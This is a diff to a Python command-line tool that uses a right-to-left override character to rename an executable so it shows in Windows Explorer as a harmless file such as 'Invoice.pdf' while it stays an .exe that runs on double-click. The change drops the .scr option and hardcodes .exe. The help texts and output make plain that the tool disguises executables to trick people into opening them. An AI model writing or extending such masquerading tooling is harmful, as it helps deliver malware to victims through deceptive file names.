@@ -40,32 +40,29 @@ def main():
     ap.add_argument("--name", required=True, help="display name incl. fake ext, e.g. Invoice.pdf")
     ap.add_argument("--move", action="store_true", help="rename instead of copy")
     ap.add_argument("--render-only", action="store_true", help="print the rendered name and exit")
-    ap.add_argument("--real-ext", default="exe", choices=["exe", "scr"],
-                        help="real executable extension (exe or scr)")
     ap.add_argument("--print-name", action="store_true",
                     help="print the physical (RTLO) name and exit")
     args = ap.parse_args()
 
     if args.render_only:
-        print(rendered_form(camouflaged_name(args.name.strip(), "." + args.real_ext)))
+        print(rendered_form(camouflaged_name(args.name.strip(), ".exe")))
         return
     if args.print_name:
-        print(camouflaged_name(args.name.strip(), "." + args.real_ext))
+        print(camouflaged_name(args.name.strip(), ".exe"))
         return
 
     if not args.file:
         raise SystemExit("--file is required to rename")
     src = os.path.abspath(args.file)
     ext = os.path.splitext(src)[1].lower()
-    if ext not in (".scr", ".exe"):
-        raise SystemExit("source must end in .exe (or .scr) to execute on double-click")
+    if ext != ".exe":
+        raise SystemExit("source must end in .exe to execute on double-click")
 
-    real = "." + args.real_ext
-    dst = os.path.join(os.path.dirname(src), camouflaged_name(args.name.strip(), real))
+    dst = os.path.join(os.path.dirname(src), camouflaged_name(args.name.strip(), ".exe"))
     (shutil.move if args.move else shutil.copy2)(src, dst)
     print(f"[+] wrote {dst}")
     print(f"    renders in Explorer as: {rendered_form(os.path.basename(dst))}")
-    print(f"    real extension:         {real}")
+    print(f"    real extension:         .exe")
 
 
 if __name__ == "__main__":
